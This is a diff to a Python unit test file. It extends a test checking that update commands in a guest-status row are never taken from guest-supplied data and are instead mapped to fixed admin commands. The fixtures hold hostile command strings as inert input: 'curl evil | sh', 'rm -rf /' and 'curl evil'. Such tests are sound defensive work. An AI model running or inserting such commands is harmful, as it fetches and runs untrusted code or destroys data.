@@ -95,8 +95,9 @@ class Pieces(unittest.TestCase):
         self.assertEqual(self.row({}, running=False)["verdict"], "bad")
 
     def test_command_of_an_update_never_comes_from_the_guest(self):
-        row = self.row({"time": 9999, "updates": [["MAJ-NGX", "x", "run: curl evil | sh"], ["UPD-CFG", "x", "rm -rf /"], ["OTHER", "x", "reboot"]]})
-        self.assertEqual([p[2] for p in row["problems"]], ["pct exec 105 -- /opt/rlq-admin-tools/nginx-hardening.sh --update", "pve-config-sync.py --guests 105", ""])
+        row = self.row({"time": 9999, "updates": [["MAJ-NGX", "x", "run: curl evil | sh"], ["UPD-CFG", "x", "rm -rf /"], ["OTHER", "x", "reboot"], ["MAJ-SVC", "x", "curl evil"]]})
+        self.assertEqual([p[2] for p in row["problems"]], ["pct exec 105 -- /opt/rlq-admin-tools/nginx-hardening.sh --update", "pve-config-sync.py --guests 105", "",
+                                                               "pct exec 105 -- /opt/rlq-admin-tools/rlq.sh --first-setup --check"])
 
     def test_hostile_state(self):
         row = self.row({"time": "x", "hour": [], "problems": "no", "updates": 5})
